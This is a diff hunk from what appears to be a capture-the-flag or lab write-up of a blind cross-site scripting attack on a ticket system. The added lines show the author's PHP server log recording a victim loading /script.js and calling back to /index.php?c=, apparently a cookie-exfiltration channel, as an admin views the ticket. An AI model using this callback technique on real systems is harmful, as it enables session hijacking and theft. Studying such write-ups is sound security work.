@@ -210,7 +210,25 @@ Files created successfully in the 'web-server' directory.
 [Sun Dec 20 00:47:38 2026] PHP 8.4.28 Development Server (http://0.0.0.0:80) started
 ```
 
-Ill start the server, ill then us
+Ill start the server, ill then use the payload it gives me and send the request
+
+```python
+[Sun Dec 20 00:37:20 2026] PHP 8.4.28 Development Server (http://0.0.0.0:80) started
+[Sun Dec 20 00:37:38 2026] 10.0.16.113:57412 Accepted
+[Sun Dec 20 00:37:38 2026] 10.0.16.113:57412 [200]: GET /script.js
+[Sun Dec 20 00:37:38 2026] 10.0.16.113:57412 Closing
+[Sun Dec 20 00:37:38 2026] 10.0.16.113:57428 Accepted
+[Sun Dec 20 00:37:38 2026] 10.0.16.113:57428 [200]: GET /index.php?c=
+[Sun Dec 20 00:37:38 2026] 10.0.16.113:57428 Closing
+[Sun Dec 20 00:37:39 2026] 10.0.16.113:57438 Accepted
+[Sun Dec 20 00:37:39 2026] 10.0.16.113:57438 [200]: GET /script.js
+[Sun Dec 20 00:37:39 2026] 10.0.16.113:57438 Closing
+[Sun Dec 20 00:37:39 2026] 10.0.16.113:57440 Accepted
+[Sun Dec 20 00:37:39 2026] 10.0.16.113:57440 [200]: GET /index.php?c=
+[Sun Dec 20 00:37:39 2026] 10.0.16.113:57440 Closing
+```
+
+Then a few seconds later i get the admin accessing my ticket
 
 
 
